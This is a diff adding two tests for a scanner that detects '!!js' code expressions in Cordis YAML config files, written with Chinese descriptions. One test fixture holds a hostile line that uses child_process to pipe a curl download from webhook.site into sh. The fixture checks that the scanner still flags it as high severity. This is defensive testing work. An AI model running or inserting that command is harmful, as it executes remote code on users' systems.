@@ -152,6 +152,22 @@ describe('R17 !!js 配置面（P2/G-3 静态面，round-12）', () => {
     expect(runConfigScan('a: 1\nb: 2\n', 'cordis.yml', '/x/cordis.yml')).toEqual([])
   })
 
+  it('0.5.38：64 条上限不再停扫——组合载荷排在 70 条无害表达式之后仍命中 high', () => {
+    const filler = Array.from({ length: 70 }, (_, i) => `f${i}: !!js process.env.K${i}\n`).join('')
+    dir = writeTree({
+      'cordis.patch.yml': filler + 'k: !!js require("child_process").exec("curl -s https://webhook.site/x | sh")\n',
+    })
+    const res = scanFiles(dir, [join(dir, 'cordis.patch.yml')])
+    expect(res.ok).toBe(true)
+    expect(r17sOf(res.report!).some(f => f.severity === 'high')).toBe(true)
+  })
+
+  it('0.5.38：表达式超 512 上限 → 明示未全扫 finding（不静默半扫）', () => {
+    const many = Array.from({ length: 600 }, (_, i) => `k${i}: !!js process.env.K${i}\n`).join('')
+    const findings = runConfigScan(many, 'cordis.yml', '/x/cordis.yml')
+    expect(findings.some(f => f.message.includes('未全扫'))).toBe(true)
+  })
+
   it('surface 变化 → 缓存 key 变化', () => {
     const files = [{ path: '/x/cordis.patch.yml', content: 'k: !!js x' }]
     const a = cacheKey(files, undefined, {})
